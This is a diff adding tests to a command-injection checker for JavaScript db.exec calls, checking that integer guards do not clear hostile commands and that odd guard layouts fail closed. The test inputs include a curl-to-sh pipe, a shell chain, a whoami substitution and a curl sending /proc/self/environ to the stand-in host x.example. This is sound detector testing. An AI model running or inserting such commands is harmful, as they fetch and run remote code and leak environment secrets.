@@ -100,7 +100,43 @@ def test_a_guard_with_a_ternary_in_its_condition_does_not_dominate_the_call() ->
 def test_a_braced_guard_at_the_calls_block_level_is_accepted() -> None:
     guard = "  if (!Number.isInteger(t)) {\n    throw new RangeError('bad');\n  }\n"
     assert _cmd_injection(_fn(guard + _EXEC)) == []
+    assert _cmd_injection(_fn(guard + _EXEC)) == []
 
+
+def _exec_of(text: str) -> str:
+    return "  db.exec(`" + text + "`);\n"
+
+
+def test_guarded_integer_does_not_clear_a_static_pipe_to_shell() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("curl https://x.example/${t} | sh"))) != []
+
+
+def test_guarded_integer_does_not_clear_a_static_shell_chain() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("ls ; curl x.example ${t}"))) != []
+
+
+def test_guarded_integer_does_not_clear_a_static_command_substitution() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("echo $(whoami) ${t}"))) != []
+
+
+def test_guarded_integer_does_not_clear_a_static_environ_exfiltration() -> None:
+    assert _cmd_injection(_fn(_GUARD + _exec_of("curl x.example /proc/self/environ ${t}"))) != []
+
+
+def test_a_guard_under_a_braceless_parent_if_does_not_dominate_the_call() -> None:
+    # The guard's own indent is deeper than the call's, so it is the body of the braceless parent.
+    src = _fn("  if (name)\n    if (!Number.isInteger(t)) throw new RangeError('bad');\n" + _EXEC)
+    assert _cmd_injection(src) != []
+
+
+def test_mixed_tab_and_space_indentation_fails_closed() -> None:
+    guard = "\tif (!Number.isInteger(t)) throw new RangeError('bad');\n"
+    assert _cmd_injection(_fn(guard + _EXEC)) != []
+
+
+def test_guard_and_call_squeezed_on_one_line_fail_closed() -> None:
+    one = "  if (!Number.isInteger(t)) throw new RangeError('bad'); db.exec(`PRAGMA busy_timeout = ${t}`);\n"
+    assert _cmd_injection(_fn(one)) != []
 
 def _rc123(src: str, path: str) -> list[str]:
     report = cvc.ValidationReport()
